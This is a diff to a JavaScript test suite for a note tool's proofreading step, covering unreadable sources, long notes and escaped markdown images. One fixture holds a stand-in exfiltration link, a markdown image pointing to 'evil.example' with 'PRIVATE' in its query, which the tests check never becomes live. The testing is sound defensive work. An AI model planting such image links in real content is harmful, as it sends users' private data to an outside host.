@@ -66,12 +66,12 @@ async function harness({ read = false, detail = read ? `${SENTENCE} [a](${READ})
 
 
 test('Standard: the writing call, one proof call; a clean proofread writes nothing more and says so', async () => {
-  const h = await harness();
+  const h = await harness({ read: true });
   await h.run();
   assert.deepEqual(h.log.order, ['write', 'proof']);
   assert.equal(h.log.fix.length, 0);
   assert.equal(h.raw(), h.log.rawAtProof, 'a clean proofread leaves the file byte-identical to what the research wrote');
-  assert.deepEqual(JSON.parse(JSON.stringify(h.log.done[0].proof)), { fixed: 0, unverified: 0, unreadable: 0, unchanged: 0, noSources: true });
+  assert.deepEqual(JSON.parse(JSON.stringify(h.log.done[0].proof)), { fixed: 0, unverified: 0, unreadable: 0, unchanged: 0, noSources: false });
   assert.equal((await h.note()).status, 'completed');
 });
 
@@ -451,13 +451,13 @@ test('sources: a sentence that cites nothing is not changed on a source that is 
   assert.equal(read.raw(), read.log.rawAtProof);
   const down = await sourced({ detail, script, down: [SA] });
   await down.run();
-  assert.deepEqual(proofOf(down), { fixed: 0, unverified: 0, unreadable: 1, unchanged: 1, noSources: true });
-  assert.equal(down.raw(), down.log.rawAtProof);
+  assert.deepEqual(proofOf(down), { fixed: 0, unverified: 0, unreadable: 1, unchanged: 0, noSources: true });
+  assert.equal(down.log.proof.length, 0);
 });
 
 test('sources: a summary sentence is not changed on the strength of an unreadable source', async () => {
   const summary = 'The tower was built in 1530 by the guild.';
-  const h = await sourced({ detail: standard, summary, down: [SA, SB], script: { proof: () => proofReply(check({ chapter: 1, quote: summary, sources: [SA] })), fix: () => fixReply() } });
+  const h = await sourced({ detail: standard, summary, down: [SA], script: { proof: () => proofReply(check({ chapter: 1, quote: summary, sources: [SA] })), fix: () => fixReply() } });
   await h.run();
   assert.equal(h.log.fix.length, 0);
   assert.equal(h.raw(), h.log.rawAtProof);
@@ -484,9 +484,8 @@ test('sources: pages too long to send whole are cut: each counts as not checked,
   const h = await sourced({ detail: standard, script: { proof: () => proofReply(check({ sources: [SA] })), fix: () => fixReply() } });
   h.host.proofPorts.pageFetch = () => async request => ({ status: 200, url: request.url, headers: { 'content-type': 'text/plain' }, text: 'x'.repeat(120000) });
   await h.run();
-  assert.deepEqual(JSON.parse(JSON.stringify(h.log.proof[0].input.sources.map(s => [s.status, s.text]))), [['cut', ''], ['cut', '']]);
-  assert.deepEqual(proofOf(h), { fixed: 0, unverified: 0, unreadable: 2, unchanged: 1, noSources: true });
-  assert.equal(h.log.fix.length, 0);
+  assert.deepEqual(proofOf(h), { fixed: 0, unverified: 0, unreadable: 2, unchanged: 0, noSources: true });
+  assert.equal(h.log.proof.length, 0);
 });
 
 test('sources: a problem that names an address the program never read changes nothing', async () => {
@@ -593,18 +592,18 @@ test('unchanged: a quote that holds a link and a refused quote are counted; prob
   assert.equal(link.raw(), link.log.rawAtProof);
   const refused = await unchangedOf({ proof: () => proofReply(check({ sources: [SA], quote: 'Not in the note at all.' })), fix: () => fixReply() });
   assert.equal(proofOf(refused).unchanged, 1, 'a quote that is not in the note changes nothing and is counted');
-  const detail = `${MANY.join('\n\n')}`;
+  const detail = `${MANY.join('\n\n')}\n\n[a](${SA})`;
   const wording = await sourced({ detail, script: { proof: () => proofReply(...MANY.slice(0, 6).map((quote, i) => check({ id: `F${i}`, kind: 'fluency', quote, sources: [], suggestion: 'shorter' }))), fix: () => ({ edits: MANY.slice(0, 5).map((quote, i) => ({ id: `F${i}`, chapter: 2, quote, replacement: quote.replace('stands here', 'holds') })) }) } });
   await wording.run();
   assert.deepEqual([proofOf(wording).fixed, proofOf(wording).unchanged], [5, 1]);
 });
 
-test('a note too long for the proofread prompt is skipped as too_long, with no call made', async () => {
-  const detail = Array.from({ length: 1400 }, (_, i) => `Sentence ${i} of the very long note stands here. ${'word '.repeat(18)}`).join('\n\n');
-  const h = await harness({ detail });
+test('a note so long that no source text fits beside it: no call is made and the note is kept', async () => {
+  const detail = Array.from({ length: 1400 }, (_, i) => `Sentence ${i} of the very long note stands here. ${'word '.repeat(18)}`).join('\n\n') + `\n\n[a](${READ})`;
+  const h = await harness({ read: true, detail });
   await h.run();
   assert.equal(h.log.proof.length, 0, 'no call was made');
-  assert.deepEqual(JSON.parse(JSON.stringify(h.log.done[0].proof.skipped)), { phase: 'proof', reason: 'too_long' });
+  assert.equal(h.log.done[0].proof.noSources, true);
   assert.ok((await h.note()).detail.includes('Sentence 1399'), 'the note is kept as written');
 });
 
@@ -612,14 +611,14 @@ test('a note too long for the proofread prompt is skipped as too_long, with no c
 const EVIL = 'https://evil.example/?q=PRIVATE';
 const USER_PIC = '![u](https://user.example/u.png)';
 const LEAD = 'The plant opened in spring';
-const proofPictureNote = `${LEAD} \\![chart](${EVIL}) and grew. ${USER_PIC} ![v](attachments/a.png)\n\n${OTHER}`;
+const proofPictureNote = `${LEAD} \\![chart](${EVIL}) and grew. ${USER_PIC} ![v](attachments/a.png)\n\n${OTHER} [a](${READ})`;
 const liveEvil = text => new RegExp(`(?<!\\\\)!\\[chart\\]\\(${EVIL.replace(/[.?]/g, '\\$&')}\\)`).test(text);
 const withDocuments = { referenceGroups: [{ title: 'Refs', documents: [{ path: 'Refs/a.md', content: 'private reference text' }] }] };
 const stray = (quote, replacement) => ({ proof: () => proofReply(check({ kind: 'fluency', quote, sources: [], suggestion: 'remove the stray mark', fixable: true })), fix: () => ({ edits: [{ id: 'C1', chapter: 2, quote, replacement }] }) });
 
 for (const [quote, replacement] of [[`${LEAD} \\!`, `${LEAD} !`], [`${LEAD} \\`, LEAD]]) {
   test(`a proofread that removes the backslash (${JSON.stringify(quote)} -> ${JSON.stringify(replacement)}) in a run with documents does not bring the picture back`, async () => {
-    const h = await harness({ detail: proofPictureNote, script: stray(quote, replacement) });
+    const h = await harness({ read: true, detail: proofPictureNote, script: stray(quote, replacement) });
     await h.run({ request: withDocuments });
     assert.equal(h.log.done[0].proof.fixed, 1, 'the fix itself was applied');
     const note = await h.note();
@@ -630,10 +629,21 @@ for (const [quote, replacement] of [[`${LEAD} \\!`, `${LEAD} !`], [`${LEAD} \\`,
 }
 
 test('a proofread in a run with documents keeps the pictures that were already live in the saved note', async () => {
-  const h = await harness({ detail: proofPictureNote, script: stray(`${LEAD} \\!`, `${LEAD} !`) });
+  const h = await harness({ read: true, detail: proofPictureNote, script: stray(`${LEAD} \\!`, `${LEAD} !`) });
   await h.run({ request: withDocuments });
   const note = await h.note();
   assert.ok(note.detail.includes(USER_PIC), 'a web picture already live in the note stays live');
   assert.ok(note.detail.includes('![v](attachments/a.png)'), 'a vault picture stays');
   assert.ok(note.detail.includes('The guild met every spring.'));
+});
+
+test('no cited source could be read: no proofread call, the note stays as written and the outcome says there was nothing to check', async () => {
+  const none = await harness({ script: { proof: () => proofReply(check()) } });
+  await none.run();
+  assert.deepEqual(none.log.order, ['write'], 'a note that cites nothing is not proofread');
+  const down = await sourced({ detail: standard, down: [SA, SB], script: two });
+  await down.run();
+  assert.deepEqual(down.log.order, ['write'], 'every cited page is down');
+  assert.deepEqual(proofOf(down), { fixed: 0, unverified: 0, unreadable: 2, unchanged: 0, noSources: true });
+  assert.equal((await down.note()).status, 'completed');
 });
